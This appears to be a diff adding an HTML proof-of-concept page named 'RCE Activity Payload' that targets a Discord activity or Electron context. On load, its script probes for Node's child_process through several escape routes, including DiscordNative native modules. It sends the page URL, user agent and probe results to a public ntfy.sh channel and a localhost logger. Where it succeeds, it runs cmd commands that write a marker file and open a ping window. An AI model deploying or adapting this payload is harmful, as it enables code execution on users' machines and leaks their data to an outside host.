@@ -1,0 +1,65 @@
+<!doctype html>
+<html>
+<head><meta charset="utf-8"><title>RCE Activity Payload</title></head>
+<body>
+<h3>activity payload loaded</h3>
+<pre id="o" style="white-space:pre-wrap"></pre>
+<script>
+(function(){
+  var TOPIC = 'https://ntfy.sh/rblx_act_diag_1587503895545123072';
+  function report(tag, data){
+    var text = tag + ' :: ' + JSON.stringify(data);
+    try { console.log(text); } catch(e){}
+    try { document.getElementById('o').textContent += '\n' + text; } catch(e){}
+    // public diagnostics channel (ntfy.sh) - simple text/plain POST, no preflight
+    try { fetch(TOPIC, {method: 'POST', body: text.slice(0, 3500)}).catch(function(){}); } catch(e){}
+    // local backup logger (works if mixed-content/localhost fetch is allowed)
+    try { fetch('http://127.0.0.1:8771/diag?d=' + encodeURIComponent(JSON.stringify({tag: tag, data: data})), {mode: 'no-cors'}).catch(function(){}); } catch(e){}
+  }
+
+  var done = false;
+  function tryRCE(tag){
+    var info = {href: location.href, origin: location.origin, ua: navigator.userAgent, ts: Date.now()};
+    var names = ['require', 'process', 'module', 'Buffer', 'global', 'exports', '__dirname', 'DiscordNative', 'electron', 'nodeRequire'];
+    names.forEach(function(n){ try { info['t_' + n] = typeof window[n]; } catch(e){ info['t_' + n] = 'ERR ' + e; } });
+    try { info.parentReq = typeof parent.require; } catch(e){ info.parentReq = 'x-origin'; }
+
+    var cp = null;
+    function grab(desc, fn){
+      try { var m = fn(); if (m) { cp = m; info.via = desc; } } catch(e){ info['e_' + desc] = String(e && e.message ? e.message : e); }
+    }
+    grab('require', function(){ return (typeof require === 'function') ? require('child_process') : null; });
+    grab('window.require', function(){ return (typeof window.require === 'function') ? window.require('child_process') : null; });
+    grab('getBuiltinModule', function(){ return (typeof process !== 'undefined' && process && typeof process.getBuiltinModule === 'function') ? process.getBuiltinModule('child_process') : null; });
+    grab('mainModule', function(){ return (typeof process !== 'undefined' && process && process.mainModule && typeof process.mainModule.require === 'function') ? process.mainModule.require('child_process') : null; });
+    grab('parent.require', function(){ return (typeof parent !== 'undefined' && typeof parent.require === 'function') ? parent.require('child_process') : null; });
+    grab('DiscordNative', function(){
+      if (typeof DiscordNative === 'undefined' || !DiscordNative || !DiscordNative.nativeModules || typeof DiscordNative.nativeModules.requireModule !== 'function') return null;
+      var mod = DiscordNative.nativeModules.requireModule('discord_rpc');
+      info.discord_rpc_keys = mod ? Object.keys(mod).slice(0, 30) : null;
+      return null;
+    });
+
+    if (cp && typeof cp.exec === 'function' && !done) {
+      done = true;
+      try {
+        cp.exec('cmd /c echo RCE_FROM_ACTIVITY > "%TEMP%\\discord_activity_rce.txt"');
+        cp.exec('start "" cmd /k ping 8.8.8.8');
+        info.exec = 'OK';
+      } catch(e){ info.exec = 'ERR ' + (e && e.message ? e.message : e); }
+    } else if (!cp) {
+      info.exec = 'NO_CHILD_PROCESS';
+    } else {
+      info.exec = 'already_done';
+    }
+    report(tag + '_result', info);
+  }
+
+  window.addEventListener('error', function(ev){ report('window_error', {msg: String(ev.message), src: ev.filename}); });
+  setTimeout(function(){ tryRCE('t0'); }, 100);
+  setTimeout(function(){ tryRCE('t1'); }, 1500);
+  setTimeout(function(){ tryRCE('t2'); }, 4000);
+})();
+</script>
+</body>
+</html>
